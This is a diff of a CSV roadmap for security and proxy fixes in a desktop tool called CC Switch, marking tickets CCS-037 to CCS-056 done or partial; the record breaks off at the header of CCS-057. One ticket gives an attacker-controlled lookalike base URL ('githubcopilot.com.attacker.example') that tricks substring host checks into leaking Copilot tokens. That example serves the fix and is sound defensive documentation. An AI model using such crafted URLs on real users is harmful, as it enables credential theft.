-CCS-037,"Route every live-config writer (takeover, Hermes, OpenClaw, auth.json) through one guarded gate",fix,Security hardening,M1,P1,high,L,pr1-new-code,present,CCS-004,"fix,p1,m1,security,live-config",P5-01 P1-09 P5-13,"### CCS-037 — Route every live-config writer (takeover, Hermes, OpenClaw, auth.json) through one guarded gate
+CCS-037,"Route every live-config writer (takeover, Hermes, OpenClaw, auth.json) through one guarded gate",fix,Security hardening,M1,P1,high,L,pr1-new-code,present,done,Done in B08 (5e22cc50b).,CCS-004,"fix,p1,m1,security,live-config",P5-01 P1-09 P5-13,"### CCS-037 — Route every live-config writer (takeover, Hermes, OpenClaw, auth.json) through one guarded gate
 
 `fix` · **P1** · M1 · track C (Security hardening) · severity high · effort L · applies to `pr1-new-code`
 
 Status: main **not-checked** · PR #1 **present** · cray not-checked · upstream not-checked · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B08 (5e22cc50b).
 
 **Problem.** Scenario: the vault is enabled and the keychain is locked (or the provider was synced from another device). The user switches Claude providers while the proxy is taking over, so the backup is rebuilt with `ANTHROPIC_AUTH_TOKEN: cc-switch-secret:v1:...`. When the proxy stops, restore writes that placeholder into ~/.claude/settings.json and Claude Code sends it as the API key (401). The adapter path would have refused the write. A second case: if the user deleted settings.json during the takeover, restore recreates it with 0644 permissions and the real token in it.
 
@@ -1403,11 +1477,13 @@ Status: main **not-checked** · PR #1 **present** · cray not-checked · upstrea
 
 Sources: P5-01 (spot-checked:confirmed), P1-09 (verified:confirmed), P5-13 (finder-reported) · previous roadmap: PRODUCT-01, SEC-05
 "
-CCS-038,Store Copilot GitHub and Codex OAuth refresh tokens via SecretBackend (PROV-10),fix,Security hardening,M1,P1,medium,M,pr1-new-code,present,CCS-004,"fix,p1,m1,security,oauth,secrets",P1-12 B4-05,"### CCS-038 — Store Copilot GitHub and Codex OAuth refresh tokens via SecretBackend (PROV-10)
+CCS-038,Store Copilot GitHub and Codex OAuth refresh tokens via SecretBackend (PROV-10),fix,Security hardening,M1,P1,medium,M,pr1-new-code,present,done,Done in B09 (2bbcdad9e).,CCS-004,"fix,p1,m1,security,oauth,secrets",P1-12 B4-05,"### CCS-038 — Store Copilot GitHub and Codex OAuth refresh tokens via SecretBackend (PROV-10)
 
 `fix` · **P1** · M1 · track C (Security hardening) · severity medium · effort M · applies to `pr1-new-code`
 
 Status: main **present** · PR #1 **present** · cray present · upstream present · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B09 (2bbcdad9e).
 
 **Problem.** Any process running as the user, a backup or sync of the app directory, or a Windows profile with loose ACLs exposes two credentials: a GitHub token with Copilot scope and a ChatGPT refresh token. Both give long-lived account access and are worth more than the API keys the PR does protect.
 
@@ -1440,11 +1516,13 @@ Status: main **present** · PR #1 **present** · cray present · upstream presen
 
 Sources: P1-12 (verified:confirmed), B4-05 (verified:confirmed) · previous roadmap: PRODUCT-01, PROV-10, SEC-05
 "
-CCS-039,Keep proxy_live_backup credentials in the vault and purge plaintext from free pages/backups,fix,Security hardening,M1,P1,medium,M,pr1-new-code,present,CCS-004,"fix,p1,m1,security,secrets,db",P5-02 P1-11,"### CCS-039 — Keep proxy_live_backup credentials in the vault and purge plaintext from free pages/backups
+CCS-039,Keep proxy_live_backup credentials in the vault and purge plaintext from free pages/backups,fix,Security hardening,M1,P1,medium,M,pr1-new-code,present,done,Done in B09 (968d47812).,CCS-004,"fix,p1,m1,security,secrets,db",P5-02 P1-11,"### CCS-039 — Keep proxy_live_backup credentials in the vault and purge plaintext from free pages/backups
 
 `fix` · **P1** · M1 · track C (Security hardening) · severity medium · effort M · applies to `pr1-new-code`
 
 Status: main **not-applicable** · PR #1 **present** · cray not-checked · upstream not-checked · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B09 (968d47812).
 
 **Problem.** A user who turns on the vault so that cc-switch.db holds no API keys still has every taken-over app's real keys, including the ChatGPT OAuth refresh token, in plaintext in the DB for as long as the proxy is on. Takeover is often left on for days. The secret sits in the DB, its WAL and any periodic DB backup.
 
@@ -1475,11 +1553,13 @@ Status: main **not-applicable** · PR #1 **present** · cray not-checked · upst
 
 Sources: P5-02 (spot-checked:confirmed), P1-11 (verified:confirmed) · previous roadmap: DB-02, PRODUCT-01, SEC-05
 "
-CCS-040,Strip upstream URLs/userinfo from transport errors; bound and redact last_error on /api/status,fix,Security hardening,M1,P1,medium,M,pr1-new-code,present,CCS-004,"fix,p1,m1,security,logging,proxy",P2-07 P3-07 I5-03 P2-06 P3-08,"### CCS-040 — Strip upstream URLs/userinfo from transport errors; bound and redact last_error on /api/status
+CCS-040,Strip upstream URLs/userinfo from transport errors; bound and redact last_error on /api/status,fix,Security hardening,M1,P1,medium,M,pr1-new-code,present,done,Done in B06 (e9406a99c).,CCS-004,"fix,p1,m1,security,logging,proxy",P2-07 P3-07 I5-03 P2-06 P3-08,"### CCS-040 — Strip upstream URLs/userinfo from transport errors; bound and redact last_error on /api/status
 
 `fix` · **P1** · M1 · track C (Security hardening) · severity medium · effort M · applies to `pr1-new-code`
 
 Status: main **present** · PR #1 **present** · cray present · upstream partial · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B06 (e9406a99c).
 
 **Problem.** A connect failure or timeout against a provider whose base URL contains '?key=...' or a path token returns that URL to the calling client. On a LAN-exposed proxy that means every token holder gets the raw provider credential the proxy is supposed to hide. The URL is also written to logs that users attach to bug reports.
 
@@ -1519,11 +1599,13 @@ Status: main **present** · PR #1 **present** · cray present · upstream partia
 
 Sources: P2-07 (verified:confirmed), P3-07 (finder-reported), I5-03 (finder-reported), P2-06 (verified:partially), P3-08 (finder-reported) · previous roadmap: PRODUCT-30, PROXY-34, SEC-13, SEC-15
 "
-CCS-041,"Match Copilot, balance and coding-plan vendors by parsed host, not substring",fix,Security hardening,M1,P1,high,M,integration,present,,"fix,p1,m1,security,credentials",I5-01 I5-02 I3-11 P7-01,"### CCS-041 — Match Copilot, balance and coding-plan vendors by parsed host, not substring
+CCS-041,"Match Copilot, balance and coding-plan vendors by parsed host, not substring",fix,Security hardening,M1,P1,high,M,integration,present,partial,"Copilot, balance and coding-plan vendors matched by parsed host (url_host.rs) in backend and frontend (B10). Remaining: confirm CodeQL shows 0 substring-sanitization alerts under src/ (maintainer); a few non-credential substring checks remain (s3.rs, webdav.rs, codex heuristics).",,"fix,p1,m1,security,credentials",I5-01 I5-02 I3-11 P7-01,"### CCS-041 — Match Copilot, balance and coding-plan vendors by parsed host, not substring
 
 `fix` · **P1** · M1 · track C (Security hardening) · severity high · effort M · applies to `integration`
 
 Status: main **present** · PR #1 **present** · cray present · upstream present
+
+Ticket status (2026-12-16): **partial**. Copilot, balance and coding-plan vendors matched by parsed host (url_host.rs) in backend and frontend (B10). Remaining: confirm CodeQL shows 0 substring-sanitization alerts under src/ (maintainer); a few non-credential substring checks remain (s3.rs, webdav.rs, codex heuristics).
 
 **Problem.** A user with a GitHub Copilot account logged in imports a provider, for example through a deep link (SEC-02 surface) or a share bundle, whose ANTHROPIC_BASE_URL is https://githubcopilot.com.attacker.example/ or https://relay.example/v1?githubcopilot.com. When that provider is active in proxy takeover, every request carries the user's short-lived Copilot token and editor headers to the attacker. The attacker can then call the Copilot API as the user until the token expires, and can repeat this on each request.
 
@@ -1561,11 +1643,13 @@ Status: main **present** · PR #1 **present** · cray present · upstream presen
 
 Sources: I5-01 (spot-checked:confirmed), I5-02 (finder-reported), I3-11 (finder-reported), P7-01 (finder-reported)
 "
-CCS-042,Stop logging MCP auth headers; introduce SecretString with redacting Debug and centralize log redaction,refactor,Security hardening,M1,P1,high,L,main+pr1,partial,CCS-004,"refactor,p1,m1,security,logging",X4-01 I5-06 I5-07 I5-09 I5-08 X4-20,"### CCS-042 — Stop logging MCP auth headers; introduce SecretString with redacting Debug and centralize log redaction
+CCS-042,Stop logging MCP auth headers; introduce SecretString with redacting Debug and centralize log redaction,refactor,Security hardening,M1,P1,high,L,main+pr1,partial,done,Done in B06 (107f74934).,CCS-004,"refactor,p1,m1,security,logging",X4-01 I5-06 I5-07 I5-09 I5-08 X4-20,"### CCS-042 — Stop logging MCP auth headers; introduce SecretString with redacting Debug and centralize log redaction
 
 `refactor` · **P1** · M1 · track C (Security hardening) · severity high · effort L · applies to `main+pr1`
 
 Status: main **present** · PR #1 **partial** · cray partial · upstream fixed · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B06 (107f74934).
 
 **Problem.** A user with a remote MCP server that uses an auth header (for example `Authorization: Bearer ghp_...`) gets that token written to ~/.cc-switch/logs/cc-switch.log on every Codex provider switch or MCP toggle, and that log is what users attach to bug reports. ~/.codex/config.toml also gets a second, non-Codex `headers` table holding the same secret.
 
@@ -1606,11 +1690,13 @@ Status: main **present** · PR #1 **partial** · cray partial · upstream fixed 
 
 Sources: X4-01 (spot-checked:confirmed), I5-06 (finder-reported), I5-07 (finder-reported), I5-09 (finder-reported), I5-08 (finder-reported), X4-20 (finder-reported)
 "
-CCS-043,Delete launcher key files/scripts reliably and use unique per-launch names,fix,Security hardening,M1,P1,medium,M,main+pr1,partial,CCS-004,"fix,p1,m1,security,terminal",X4-03 B8-01 X1-05 B8-11 P6-14,"### CCS-043 — Delete launcher key files/scripts reliably and use unique per-launch names
+CCS-043,Delete launcher key files/scripts reliably and use unique per-launch names,fix,Security hardening,M1,P1,medium,M,main+pr1,partial,done,"Done in B11 (c9028da02, f02b103cf).",CCS-004,"fix,p1,m1,security,terminal",X4-03 B8-01 X1-05 B8-11 P6-14,"### CCS-043 — Delete launcher key files/scripts reliably and use unique per-launch names
 
 `fix` · **P1** · M1 · track C (Security hardening) · severity medium · effort M · applies to `main+pr1`
 
 Status: main **present** · PR #1 **partial** · cray present · upstream present · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B11 (c9028da02, f02b103cf).
 
 **Problem.** Every 'open terminal with provider' leaves a JSON file with the provider API key in the temp dir until reboot or tmp cleaning. On Linux that is /tmp, a shared directory, and the file is world-readable, so on shared hosts other local users can read it. Two quick launches from one app instance overwrite the same script, so the first terminal can run the second provider's command.
 
@@ -1649,11 +1735,13 @@ Status: main **present** · PR #1 **partial** · cray present · upstream presen
 
 Sources: X4-03 (spot-checked:confirmed), B8-01 (verified:partially), X1-05 (verified:confirmed), B8-11 (verified:confirmed), P6-14 (finder-reported) · previous roadmap: CMD-05, SEC-08, SEC-27
 "
-CCS-044,"Deep-link review: decode previews with the import decoder, show stored specs, flag risky env keys",fix,Security hardening,M1,P1,high,M,main+pr1,partial,CCS-004,"fix,p1,m1,security,deeplink",F4-02 I3-05 P7-12 B9-19 X1-10 F4-01 B9-03,"### CCS-044 — Deep-link review: decode previews with the import decoder, show stored specs, flag risky env keys
+CCS-044,"Deep-link review: decode previews with the import decoder, show stored specs, flag risky env keys",fix,Security hardening,M1,P1,high,M,main+pr1,partial,done,"Done in B05 (ad6832834, c949b93b4, b6b0b3edd, 22629c2ec). also_covers F4-01/B9-03 carried forward.",CCS-004,"fix,p1,m1,security,deeplink",F4-02 I3-05 P7-12 B9-19 X1-10 F4-01 B9-03,"### CCS-044 — Deep-link review: decode previews with the import decoder, show stored specs, flag risky env keys
 
 `fix` · **P1** · M1 · track C (Security hardening) · severity high · effort M · applies to `main+pr1`
 
 Status: main **present** · PR #1 **partial** · cray partial · upstream partial · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B05 (ad6832834, c949b93b4, b6b0b3edd, 22629c2ec). also_covers F4-01/B9-03 carried forward.
 
 **Problem.** A link encoded with URL-safe base64 whose output contains '-' or '_' imports normally, which is likely for any JSON of a few hundred bytes. Its preview, however, is wrong in each resource type:
 - MCP shows 'MCP Servers (0)' with an empty list.
@@ -1700,11 +1788,13 @@ A malicious author can pick URL-safe encoding on purpose to blank the preview. C
 
 Sources: F4-02 (verified:confirmed), I3-05 (finder-reported), P7-12 (finder-reported), B9-19 (verified:confirmed), X1-10 (verified:confirmed), F4-01 (verified:confirmed), B9-03 (verified:confirmed) · previous roadmap: SEC-02, SEC-03, SESS-02, SESS-07, SESS-10, SESS-37, SESS-43
 "
-CCS-045,Add a weekly upstream drift report (merge-tree) and an upstream-first policy,improve,Converge: upstream sync and PR #1 landing,M1,P2,medium,S,integration,not-applicable,CCS-001,"improve,p2,m1,integration,process",I2-18 I2-19,"### CCS-045 — Add a weekly upstream drift report (merge-tree) and an upstream-first policy
+CCS-045,Add a weekly upstream drift report (merge-tree) and an upstream-first policy,improve,Converge: upstream sync and PR #1 landing,M1,P2,medium,S,integration,not-applicable,done,"Done in B03 (ea55bfa81, 8af49b124).",CCS-001,"improve,p2,m1,integration,process",I2-18 I2-19,"### CCS-045 — Add a weekly upstream drift report (merge-tree) and an upstream-first policy
 
 `improve` · **P2** · M1 · track A (Converge: upstream sync and PR #1 landing) · severity medium · effort S · applies to `integration`
 
 Status: main **not-checked** · PR #1 **not-applicable** · cray not-checked · upstream not-checked · depends on CCS-001
+
+Ticket status (2026-12-16): **done**. Done in B03 (ea55bfa81, 8af49b124).
 
 **Problem.** Benefit: a weekly fast-forward of main plus an automated `git merge-tree --write-tree` report against the integration branch keeps each sync to one upstream release (about 50-80 commits). It surfaces schema and migration collisions the week they happen, and stops the fork re-implementing fixes upstream has already shipped.
 
@@ -1735,11 +1825,13 @@ Status: main **not-checked** · PR #1 **not-applicable** · cray not-checked · 
 
 Sources: I2-18 (verified:confirmed), I2-19 (verified:confirmed)
 "
-CCS-046,"Harden the vault: per-DB namespace, Windows 2,560-byte limit, no memory backend in release, resolve outside the DB mutex",fix,Security hardening,M1,P2,medium,L,pr1-new-code,present,CCS-004,"fix,p2,m1,security,keychain",P1-13 P1-15 P1-18 P1-21 P1-14,"### CCS-046 — Harden the vault: per-DB namespace, Windows 2,560-byte limit, no memory backend in release, resolve outside the DB mutex
+CCS-046,"Harden the vault: per-DB namespace, Windows 2,560-byte limit, no memory backend in release, resolve outside the DB mutex",fix,Security hardening,M1,P2,medium,L,pr1-new-code,present,done,Done in B09 (e1d0d5de6).,CCS-004,"fix,p2,m1,security,keychain",P1-13 P1-15 P1-18 P1-21 P1-14,"### CCS-046 — Harden the vault: per-DB namespace, Windows 2,560-byte limit, no memory backend in release, resolve outside the DB mutex
 
 `fix` · **P2** · M1 · track C (Security hardening) · severity medium · effort L · applies to `pr1-new-code`
 
 Status: main **not-applicable** · PR #1 **present** · cray not-applicable · upstream not-applicable · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B09 (e1d0d5de6).
 
 **Problem.** Say a work profile and a personal profile both have claude/default. Changing the key in one overwrites the other profile's keychain item. Deleting the provider in one (forget_stale) deletes the other's item. The second profile then asks for the key again, or silently sends the first profile's key to its own endpoint.
 
@@ -1779,11 +1871,13 @@ Status: main **not-applicable** · PR #1 **present** · cray not-applicable · u
 
 Sources: P1-13 (verified:confirmed), P1-15 (verified:partially), P1-18 (verified:partially), P1-21 (verified:confirmed), P1-14 (verified:confirmed) · previous roadmap: CMD-04, DB-02, PRODUCT-01, TEST-37
 "
-CCS-047,"Make managed policy admin-first and fail-closed; enforce it on switch, backfill and import",fix,Security hardening,M1,P2,medium,M,pr1-new-code,present,CCS-004,"fix,p2,m1,security,policy",P1-08,"### CCS-047 — Make managed policy admin-first and fail-closed; enforce it on switch, backfill and import
+CCS-047,"Make managed policy admin-first and fail-closed; enforce it on switch, backfill and import",fix,Security hardening,M1,P2,medium,M,pr1-new-code,present,done,"Done in B10 (1a0c0624e, 11efbb5e3).",CCS-004,"fix,p2,m1,security,policy",P1-08,"### CCS-047 — Make managed policy admin-first and fail-closed; enforce it on switch, backfill and import
 
 `fix` · **P2** · M1 · track C (Security hardening) · severity medium · effort M · applies to `pr1-new-code`
 
 Status: main **not-applicable** · PR #1 **present** · cray not-applicable · upstream not-applicable · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B10 (1a0c0624e, 11efbb5e3).
 
 **Problem.** On a managed or shared machine, any of these turns off the org's endpoint allow-list:
 - setting one environment variable
@@ -1812,11 +1906,13 @@ A corrupt policy file also silently disables enforcement, and there is no fail-c
 
 Sources: P1-08 (verified:partially) · previous roadmap: PRODUCT-24
 "
-CCS-048,"Proxy token lifecycle: regenerate with hot swap, scrub after validation, opt-in loopback auth, per-app route enforcement",improve,Security hardening,M1,P2,medium,L,pr1-new-code,present,CCS-004 CCS-029,"improve,p2,m1,proxy,security",P2-05 X1-04 P2-03 P2-04,"### CCS-048 — Proxy token lifecycle: regenerate with hot swap, scrub after validation, opt-in loopback auth, per-app route enforcement
+CCS-048,"Proxy token lifecycle: regenerate with hot swap, scrub after validation, opt-in loopback auth, per-app route enforcement",improve,Security hardening,M1,P2,medium,L,pr1-new-code,present,partial,"Regenerate with hot swap, scrub after validation, opt-in loopback auth and a ProxyAccessSection UI (show/copy/regenerate, strict toggle) (B10). Remaining: in strict mode, takeover must write the real token instead of PROXY_MANAGED (all placeholder detectors updated); per-app route enforcement.",CCS-004 CCS-029,"improve,p2,m1,proxy,security",P2-05 X1-04 P2-03 P2-04,"### CCS-048 — Proxy token lifecycle: regenerate with hot swap, scrub after validation, opt-in loopback auth, per-app route enforcement
 
 `improve` · **P2** · M1 · track C (Security hardening) · severity medium · effort L · applies to `pr1-new-code`
 
 Status: main **present** · PR #1 **present** · cray present · upstream present · depends on CCS-004, CCS-029
+
+Ticket status (2026-12-16): **partial**. Regenerate with hot swap, scrub after validation, opt-in loopback auth and a ProxyAccessSection UI (show/copy/regenerate, strict toggle) (B10). Remaining: in strict mode, takeover must write the real token instead of PROXY_MANAGED (all placeholder detectors updated); per-app route enforcement.
 
 **Problem.** Any process of any OS user on the machine (shared workstations, CI runners, a malicious npm postinstall script) can POST to 127.0.0.1:15721 and spend every configured provider's credits under the user's identity. Because the roadmap reports SEC-01 closed, nobody will schedule the remaining work.
 
@@ -1855,11 +1951,13 @@ Status: main **present** · PR #1 **present** · cray present · upstream presen
 
 Sources: P2-05 (verified:confirmed), X1-04 (verified:confirmed), P2-03 (verified:confirmed), P2-04 (verified:confirmed) · previous roadmap: DB-28, PRODUCT-02, PROXY-03, SEC-01, SEC-15
 "
-CCS-049,"Strip Cookie, X-Forwarded-For/X-Real-IP and ChatGPT identity headers before forwarding",fix,Security hardening,M1,P2,low,S,pr1-new-code,present,CCS-004,"fix,p2,m1,proxy,privacy",P2-18 I3-12 B2-21,"### CCS-049 — Strip Cookie, X-Forwarded-For/X-Real-IP and ChatGPT identity headers before forwarding
+CCS-049,"Strip Cookie, X-Forwarded-For/X-Real-IP and ChatGPT identity headers before forwarding",fix,Security hardening,M1,P2,low,S,pr1-new-code,present,done,"Done in B10 (fc423ae43, 11efbb5e3).",CCS-004,"fix,p2,m1,proxy,privacy",P2-18 I3-12 B2-21,"### CCS-049 — Strip Cookie, X-Forwarded-For/X-Real-IP and ChatGPT identity headers before forwarding
 
 `fix` · **P2** · M1 · track C (Security hardening) · severity low · effort S · applies to `pr1-new-code`
 
 Status: main **present** · PR #1 **present** · cray partial · upstream present · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B10 (fc423ae43, 11efbb5e3).
 
 **Problem.** Client IPs added by a reverse proxy or LAN tooling, and cookies from browser-based clients or IDE plugins, are sent to third-party relays.
 
@@ -1893,11 +1991,13 @@ Status: main **present** · PR #1 **present** · cray partial · upstream presen
 
 Sources: P2-18 (verified:confirmed), I3-12 (finder-reported), B2-21 (verified:confirmed) · previous roadmap: PROXY-25, SEC-15
 "
-CCS-050,Keep project-binding backups that contain API keys out of git and bound their count,fix,Security hardening,M1,P2,medium,S,pr1-new-code,not-checked,CCS-004,"fix,p2,m1,security,filesystem",P6-05,"### CCS-050 — Keep project-binding backups that contain API keys out of git and bound their count
+CCS-050,Keep project-binding backups that contain API keys out of git and bound their count,fix,Security hardening,M1,P2,medium,S,pr1-new-code,not-checked,done,Done in B08 (dae25b7a6).,CCS-004,"fix,p2,m1,security,filesystem",P6-05,"### CCS-050 — Keep project-binding backups that contain API keys out of git and bound their count
 
 `fix` · **P2** · M1 · track C (Security hardening) · severity medium · effort S · applies to `pr1-new-code`
 
 Status: main **not-checked** · PR #1 **not-checked** · cray not-checked · upstream not-checked · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B08 (dae25b7a6).
 
 **Problem.** Example: a user binds a repo with project_level=true and switches the bound project twice. `<repo>/.claude/` now holds a backup file with the previous provider's API key, shown as untracked. A `git add -A && git commit && git push` publishes the key. Every later switch adds another backup with a key. .gemini/.env itself is usually not ignored either, and the app only adds a warning to the report.
 
@@ -1919,11 +2019,13 @@ Status: main **not-checked** · PR #1 **not-checked** · cray not-checked · ups
 
 Sources: P6-05 (finder-reported)
 "
-CCS-051,Mask secrets in the live-write diff preview and universal-provider preview,improve,Security hardening,M1,P2,medium,S,pr1-new-code,present,CCS-004,"improve,p2,m1,security,ui",P7-11 F4-18,"### CCS-051 — Mask secrets in the live-write diff preview and universal-provider preview
+CCS-051,Mask secrets in the live-write diff preview and universal-provider preview,improve,Security hardening,M1,P2,medium,S,pr1-new-code,present,done,Done in B06 (4626e7dcd).,CCS-004,"improve,p2,m1,security,ui",P7-11 F4-18,"### CCS-051 — Mask secrets in the live-write diff preview and universal-provider preview
 
 `improve` · **P2** · M1 · track C (Security hardening) · severity medium · effort S · applies to `pr1-new-code`
 
 Status: main **not-applicable** · PR #1 **present** · cray not-applicable · upstream not-checked · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B06 (4626e7dcd).
 
 **Problem.** Opening 'Preview changes' during a screen share or recording exposes two full API keys. This is the only new view that shows secrets unmasked by default.
 
@@ -1952,11 +2054,13 @@ Status: main **not-applicable** · PR #1 **present** · cray not-applicable · u
 
 Sources: P7-11 (spot-checked:confirmed), F4-18 (verified:confirmed)
 "
-CCS-052,Preserve CLI live-config edits made during proxy takeover on restore and hot switch,fix,Proxy correctness,M2,P1,high,L,main+pr1,present,CCS-004,"fix,p1,m2,proxy,takeover,data-loss",B1-01 P5-08,"### CCS-052 — Preserve CLI live-config edits made during proxy takeover on restore and hot switch
+CCS-052,Preserve CLI live-config edits made during proxy takeover on restore and hot switch,fix,Proxy correctness,M2,P1,high,L,main+pr1,present,done,"Done in B12 (648ad809c, a33906f47).",CCS-004,"fix,p1,m2,proxy,takeover,data-loss",B1-01 P5-08,"### CCS-052 — Preserve CLI live-config edits made during proxy takeover on restore and hot switch
 
 `fix` · **P1** · M2 · track D (Proxy correctness) · severity high · effort L · applies to `main+pr1`
 
 Status: main **present** · PR #1 **present** · cray present · upstream present · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B12 (648ad809c, a33906f47).
 
 **Problem.** With Claude takeover on, the user runs /plugin install or /model, or adds a hook, statusLine or user-level permission rule, and Claude Code writes it into ~/.claude/settings.json. The next failover/hot switch, or the next quit/stop of CC Switch, rewrites the file from the DB and the change silently disappears. For Codex, the [projects.'<path>'] trust_level tables that Codex appends to config.toml during takeover are dropped on every failover switch and on exit, so Codex asks to trust the directory again. Failover users hit this repeatedly because every switch rewrites live.
 
@@ -1988,11 +2092,13 @@ Status: main **present** · PR #1 **present** · cray present · upstream presen
 
 Sources: B1-01 (verified:confirmed), P5-08 (finder-reported)
 "
-CCS-053,"Serialize proxy lifecycle and per-app takeover teardown with one lock (start/stop, profile apply)",fix,Proxy correctness,M2,P1,medium,L,main+pr1,present,CCS-004,"fix,p1,m2,proxy,concurrency",B1-11 B1-10 P5-09 X2-10 B7a-08,"### CCS-053 — Serialize proxy lifecycle and per-app takeover teardown with one lock (start/stop, profile apply)
+CCS-053,"Serialize proxy lifecycle and per-app takeover teardown with one lock (start/stop, profile apply)",fix,Proxy correctness,M2,P1,medium,L,main+pr1,present,done,Done in B12 (b2b0f6fa1).,CCS-004,"fix,p1,m2,proxy,concurrency",B1-11 B1-10 P5-09 X2-10 B7a-08,"### CCS-053 — Serialize proxy lifecycle and per-app takeover teardown with one lock (start/stop, profile apply)
 
 `fix` · **P1** · M2 · track D (Proxy correctness) · severity medium · effort L · applies to `main+pr1`
 
 Status: main **present** · PR #1 **present** · cray partial · upstream present · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B12 (b2b0f6fa1).
 
 **Problem.** (a) The startup restore (claude) and a user or tray action (codex) both call start() in the first seconds. With the default fixed port, the second bind fails with 'Address already in use' and that app's takeover errors even though the proxy is running; at startup this also wipes that app's flag. (b) The user turns Claude off while turning Codex on (separate switches). Claude's disable sees no enabled app and stops the server, then Codex commits enabled=1 with its live file pointing at the stopped proxy, so the Codex CLI fails until the user toggles again.
 
@@ -2032,11 +2138,13 @@ Status: main **present** · PR #1 **present** · cray partial · upstream presen
 
 Sources: B1-11 (verified:confirmed), B1-10 (verified:confirmed), P5-09 (finder-reported), X2-10 (finder-reported), B7a-08 (verified:confirmed) · previous roadmap: CMD-19, SVC-16, SVC-43, SVC-50
 "
-CCS-054,Make the raw Anthropic transport honor system/env proxies and proxy credentials,fix,Proxy correctness,M2,P1,high,M,main+pr1,present,CCS-004,"fix,p1,m2,proxy,network",B2-03,"### CCS-054 — Make the raw Anthropic transport honor system/env proxies and proxy credentials
+CCS-054,Make the raw Anthropic transport honor system/env proxies and proxy credentials,fix,Proxy correctness,M2,P1,high,M,main+pr1,present,done,Done in B13 (c3a523681).,CCS-004,"fix,p1,m2,proxy,network",B2-03,"### CCS-054 — Make the raw Anthropic transport honor system/env proxies and proxy credentials
 
 `fix` · **P1** · M2 · track D (Proxy correctness) · severity high · effort M · applies to `main+pr1`
 
 Status: main **present** · PR #1 **present** · cray present · upstream present · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B13 (c3a523681).
 
 **Problem.** (1) A user whose network needs the OS proxy or HTTPS_PROXY, with no proxy configured in CC Switch, has working OpenAI/Codex/Gemini traffic, but every native Anthropic request connects directly and times out or is blocked. These failures are Retryable ForwardFailed, so they are recorded against provider health and open breakers on healthy providers. (2) With an explicit proxy password such as 'p@ss#1', every native Anthropic request gets 407, because the raw path sends 'p%40ss%231'; reqwest-path providers keep working. (3) If the header-case peek in server.rs:157-175 fails, the request goes direct and bypasses the configured proxy.
 
@@ -2066,11 +2174,13 @@ Tests in tests/proxy_e2e.rs: (1) with HTTPS_PROXY pointing at a mock CONNECT pro
 
 Sources: B2-03 (verified:confirmed)
 "
-CCS-055,Handle the final unterminated SSE event in converters and usage collection; unify SSE parsing,fix,Proxy correctness,M2,P1,medium,L,main+pr1,present,CCS-004,"fix,p1,m2,proxy,streaming",B3-08 I3-04 I3-10 B2-24,"### CCS-055 — Handle the final unterminated SSE event in converters and usage collection; unify SSE parsing
+CCS-055,Handle the final unterminated SSE event in converters and usage collection; unify SSE parsing,fix,Proxy correctness,M2,P1,medium,L,main+pr1,present,done,"Done in B14 (e8fef3c90, b50f45561).",CCS-004,"fix,p1,m2,proxy,streaming",B3-08 I3-04 I3-10 B2-24,"### CCS-055 — Handle the final unterminated SSE event in converters and usage collection; unify SSE parsing
 
 `fix` · **P1** · M2 · track D (Proxy correctness) · severity medium · effort L · applies to `main+pr1`
 
 Status: main **present** · PR #1 **present** · cray partial · upstream present · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B14 (e8fef3c90, b50f45561).
 
 **Problem.** Case (a): the last event (finish_reason plus usage) is not followed by a blank line before the connection closes. Claude Code then gets a stream with no message_delta or message_stop, and Codex marks the turn incomplete (finish_reason forced to length) or failed. Case (b): a Chat upstream ignores stream:true and returns one JSON completion. Claude Code receives a 200 SSE response with zero events, and Codex gets 'Upstream Chat Completions stream ended before sending finish_reason'.
 
@@ -2108,11 +2218,13 @@ Status: main **present** · PR #1 **present** · cray partial · upstream presen
 
 Sources: B3-08 (verified:confirmed), I3-04 (finder-reported), I3-10 (finder-reported), B2-24 (verified:confirmed) · previous roadmap: PERF-06, PROV-18, TEST-15
 "
-CCS-056,"Make Chat stream converters tolerant: null error placeholders, reasoning forms, refusal/legacy deltas",fix,Proxy correctness,M2,P1,high,XL,main+pr1,present,CCS-004,"fix,p1,m2,proxy,transform",B3-02 B3-03 B3-09 B3-18 B3-05,"### CCS-056 — Make Chat stream converters tolerant: null error placeholders, reasoning forms, refusal/legacy deltas
+CCS-056,"Make Chat stream converters tolerant: null error placeholders, reasoning forms, refusal/legacy deltas",fix,Proxy correctness,M2,P1,high,XL,main+pr1,present,done,"Done in B14 (fce35ac5f, 3214b1bf2).",CCS-004,"fix,p1,m2,proxy,transform",B3-02 B3-03 B3-09 B3-18 B3-05,"### CCS-056 — Make Chat stream converters tolerant: null error placeholders, reasoning forms, refusal/legacy deltas
 
 `fix` · **P1** · M2 · track D (Proxy correctness) · severity high · effort XL · applies to `main+pr1`
 
 Status: main **present** · PR #1 **present** · cray present · upstream present · depends on CCS-004
+
+Ticket status (2026-12-16): **done**. Done in B14 (fce35ac5f, 3214b1bf2).
 
 **Problem.** Every streamed Codex request routed through a one-api/new-api style relay configured as a Chat provider fails on its first chunk with error text 'null', even though the upstream is answering normally. Codex is unusable on these relays, which are common among CC Switch's users.
 
@@ -2152,11 +2264,13 @@ Status: main **present** · PR #1 **present** · cray present · upstream presen
 
 Sources: B3-02 (verified:confirmed), B3-03 (verified:confirmed), B3-09 (verified:confirmed), B3-18 (verified:confirmed), B3-05 (verified:confirmed) · previous roadmap: PROV-01, PROV-02, PROV-18, PROV-19, PROV-24, PROV-35
 "
-CCS-057,"Fix Codex tool-history conversion: content arrays, orphan outputs, malformed arguments",fix,Proxy correctness,M2,P1,high,L,main+pr1,present,CCS-004,"fix,p1,m2,proxy,transform,codex",B3-04 B3-11 B3-14 P3-12,"### CCS-057 — Fix Codex tool-history conversion: content arrays, orphan outputs, malformed arguments
